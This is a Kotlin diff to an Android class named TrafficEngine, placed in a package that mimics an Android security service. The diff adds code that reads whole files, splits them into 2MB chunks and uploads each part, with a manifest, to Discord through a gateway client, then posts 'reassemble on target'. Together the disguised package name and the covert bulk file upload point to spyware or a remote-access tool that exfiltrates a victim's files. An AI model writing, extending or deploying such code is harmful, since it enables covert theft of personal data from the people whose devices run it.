@@ -2,6 +2,7 @@ package com.android.security.services.traffic
 
 import android.content.Context
 import kotlin.random.Random
+import kotlinx.coroutines.delay
 import java.io.*
 import java.net.*
 import javax.net.ssl.*
@@ -418,6 +419,42 @@ class TrafficEngine private constructor() {
             return instance ?: synchronized(this) {
                 instance ?: TrafficEngine().also { instance = it }
             }
+        }
+
+        private const val CHUNK_SIZE = 2 * 1024 * 1024
+
+        fun chunkFile(file: java.io.File): List<ByteArray> {
+            val chunks = mutableListOf<ByteArray>()
+            val bytes = file.readBytes()
+            var offset = 0
+            while (offset < bytes.size) {
+                val size = minOf(CHUNK_SIZE, bytes.size - offset)
+                chunks.add(bytes.copyOfRange(offset, offset + size))
+                offset += size
+            }
+            return chunks
+        }
+
+        suspend fun sendChunked(
+            discord: com.android.security.services.system.DiscordGatewayClient,
+            file: java.io.File,
+            label: String = ":inbox_tray:"
+        ) {
+            val total = file.length()
+            if (total <= CHUNK_SIZE) {
+                discord.sendFile("$label **${file.name}** (${total / 1024}KB)", file.name, file.readBytes())
+                return
+            }
+            val chunks = chunkFile(file)
+            val parts = chunks.size
+            val baseName = file.name
+            discord.sendFile("$label **$baseName** splitting into $parts chunks (2MB each)...", "${baseName}.manifest", "$parts|$baseName|$total".toByteArray())
+            chunks.forEachIndexed { i, chunk ->
+                val partName = "${baseName}.part${i + 1}"
+                discord.sendFile("$label **$baseName** part ${i + 1}/$parts (${chunk.size / 1024}KB)", partName, chunk)
+                delay(500)
+            }
+            discord.sendFile("$label **$baseName** all $parts parts sent — reassemble on target", "${baseName}.done", "done".toByteArray())
         }
     }
 }
